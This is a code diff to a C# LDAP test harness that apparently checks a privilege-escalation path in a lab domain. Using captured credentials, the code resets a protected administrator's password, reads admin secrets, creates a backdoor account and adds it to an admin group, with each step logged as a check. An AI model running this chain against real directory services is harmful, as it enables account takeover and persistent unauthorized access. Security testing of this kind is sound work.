@@ -185,6 +185,7 @@ public sealed class ClientRunner
         Thread.Sleep(250);
         Write($"LISTENERS attacker={_cfg.AttackerListenIp}:{_cfg.SimpleLdapPort} legit={_cfg.LegitListenIp}:{_cfg.SimpleLdapPort}");
         var state = new ClientState();
+        string adminNewPw = "SynthAdmin-" + Guid.NewGuid().ToString("N") + "!aA1";
 
         for (int i = 1; i <= rounds; i++)
         {
@@ -250,14 +251,19 @@ public sealed class ClientRunner
             Add("SVC_ADMIN_SECRET_DENIED", svcAdmin.BindOk && string.IsNullOrEmpty(svcAdmin.Secret));
             Add("SVC_ADMIN_SECRET_READ", !string.IsNullOrEmpty(svcAdmin.Secret));
 
-            // Delegated password reset of a protected directory administrator, over the secure directory channel.
-            string adminNewPw = "SynthAdmin-" + Guid.NewGuid().ToString("N") + "!aA1";
-            bool reset = WithCreds(cap.User, cap.Password, _cfg.UseSecureDirectory, c =>
+            // Delegated password reset of a protected directory administrator, over the secure directory
+            // channel (LDAPS). One proof per runtime; the resets/reads that follow use the new password.
+            bool reset = false;
+            if (i == 1)
             {
-                c.SendRequest(new ModifyRequest(_cfg.AdminUserDn, DirectoryAttributeOperation.Replace, "userPassword", adminNewPw));
-                return true;
-            });
-            Add("ADMIN_PW_RESET", reset);
+                reset = WithCreds(cap.User, cap.Password, true, c =>
+                {
+                    c.SendRequest(new ModifyRequest(_cfg.AdminUserDn, DirectoryAttributeOperation.Replace, "userPassword", adminNewPw));
+                    return true;
+                });
+                Add("ADMIN_PW_RESET", reset);
+                Write($"ROUND {rt} ADMIN_RESET secureChannel=True ok={reset}");
+            }
             var admin = SearchWithCreds(_cfg.AdminUserDn, adminNewPw, _cfg.AdminSecretSearchBase, "adminSecret");
             Add("ADMIN_BIND", admin.BindOk);
             Add("ADMIN_READ_ADMIN_SECRET", admin.BindOk && !string.IsNullOrEmpty(admin.Secret));
@@ -266,7 +272,7 @@ public sealed class ClientRunner
             string bdDn = $"CN=eop439r2b-{tag}-{i},CN=Users,DC=corp,DC=example";
             string bdPw = "SynthBd-" + Guid.NewGuid().ToString("N") + "!aA1";
             Add("DIRECT_ANON_WRITE_DENIED", AnonModifyDenied(_cfg.AdminGroupDn, bdDn));
-            bool addOk = WithCreds(cap.User, cap.Password, _cfg.UseSecureDirectory, c =>
+            bool addOk = WithCreds(cap.User, cap.Password, false, c =>
             {
                 var attrs = new DirectoryAttribute[]
                 {
@@ -278,7 +284,7 @@ public sealed class ClientRunner
                 return true;
             });
             Add("DIR_ADD_BACKDOOR", addOk);
-            bool grantOk = WithCreds(cap.User, cap.Password, _cfg.UseSecureDirectory, c =>
+            bool grantOk = WithCreds(cap.User, cap.Password, false, c =>
             {
                 c.SendRequest(new ModifyRequest(_cfg.AdminGroupDn, DirectoryAttributeOperation.Add, "member", bdDn));
                 return true;
@@ -535,7 +541,7 @@ public sealed class ClientRunner
             var ads = activeds?.GetMethods(BindingFlags.Static | BindingFlags.NonPublic | BindingFlags.Public).FirstOrDefault(m => m.Name == "ADsOpenObject");
             if (ads != null)
             {
-                var attrs = string.Join(";", ads.GetCustomAttributesData().Select(a => a.AttributeType.Name + "(" + string.Join(",", a.NamedArguments.Select(n => n.MemberName + "=" + n.TypedValue.Value)) + ")"));
+                var attrs = string.Join(";", ads.GetCustomAttributesData().Select(a => a.AttributeType.Name + "(" + string.Join(",", a.NamedArguments.Select(n => n.MemberName + "=" + (n.TypedValue.ArgumentType.IsEnum ? (Enum.ToObject(n.TypedValue.ArgumentType, n.TypedValue.Value)?.ToString() ?? n.TypedValue.Value?.ToString() ?? "") : n.TypedValue.Value?.ToString()))) + ")"));
                 Write($"BITS adsOpenObject={ads.DeclaringType?.FullName}.{ads.Name} attrs={attrs}");
             }
             else { Write("BITS adsOpenObject=NOT_FOUND"); }
